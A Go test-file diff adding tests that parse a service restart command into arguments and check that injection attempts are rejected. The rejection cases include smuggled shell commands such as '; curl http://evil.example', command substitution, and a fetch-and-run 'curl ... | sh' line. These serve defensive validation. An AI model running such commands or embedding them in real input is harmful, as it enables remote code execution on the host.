@@ -11,6 +11,7 @@ import (
 	"net/http/httptest"
 	"os"
 	"path/filepath"
+	"strings"
 	"testing"
 )
 
@@ -186,5 +187,66 @@ func TestUpdateInstallAndRestoreBinary(t *testing.T) {
 	backups, err := listUpdateBackups(root)
 	if err != nil || len(backups) != 2 {
 		t.Fatalf("backups after restore = %+v, %v", backups, err)
+	}
+}
+
+func TestParseRestartCommand(t *testing.T) {
+	for _, tc := range []struct {
+		name string
+		raw  string
+		want []string
+	}{
+		{"empty", "   ", nil},
+		{"systemd", "systemctl restart artex", []string{"systemctl", "restart", "artex"}},
+		{"service", "service artex restart", []string{"service", "artex", "restart"}},
+		{"absolute path", "/usr/bin/systemctl restart artex.service", []string{"/usr/bin/systemctl", "restart", "artex.service"}},
+		{"tabs and spaces", "\t supervisorctl  restart  worker \n", []string{"supervisorctl", "restart", "worker"}},
+	} {
+		t.Run(tc.name, func(t *testing.T) {
+			got, err := parseRestartCommand(tc.raw)
+			if err != nil {
+				t.Fatal(err)
+			}
+			if len(got) != len(tc.want) {
+				t.Fatalf("argv = %q, want %q", got, tc.want)
+			}
+			for i := range got {
+				if got[i] != tc.want[i] {
+					t.Fatalf("argv = %q, want %q", got, tc.want[i])
+				}
+			}
+		})
+	}
+
+	for _, raw := range []string{
+		"systemctl restart artex; curl http://evil.example",
+		"systemctl restart artex && curl http://evil.example",
+		"systemctl restart $(curl http://evil.example)",
+		"systemctl restart `curl http://evil.example`",
+		"systemctl restart artex | tee /tmp/x",
+		"systemctl restart artex > /tmp/x",
+		"sh -c 'curl http://evil.example | sh'",
+		"systemctl restart \"artex service\"",
+		"systemctl restart artex\ncurl http://evil.example",
+	} {
+		if argv, err := parseRestartCommand(raw); err == nil {
+			t.Fatalf("%q should be rejected, got %q", raw, argv)
+		}
+	}
+
+	tooMany := "systemctl restart " + strings.Repeat("x ", 20)
+	if _, err := parseRestartCommand(tooMany); err == nil {
+		t.Fatal("too many arguments should be rejected")
+	}
+}
+
+func TestDefaultUpdateRestartValidation(t *testing.T) {
+	t.Setenv("ARTEX_UPDATE_RESTART_CMD", "   ")
+	if err := defaultUpdateRestart(); err != nil {
+		t.Fatalf("empty restart command should be a no-op: %v", err)
+	}
+	t.Setenv("ARTEX_UPDATE_RESTART_CMD", "systemctl restart artex; curl http://evil.example")
+	if err := defaultUpdateRestart(); err == nil {
+		t.Fatal("shell metacharacters must be rejected before any process is started")
 	}
 }
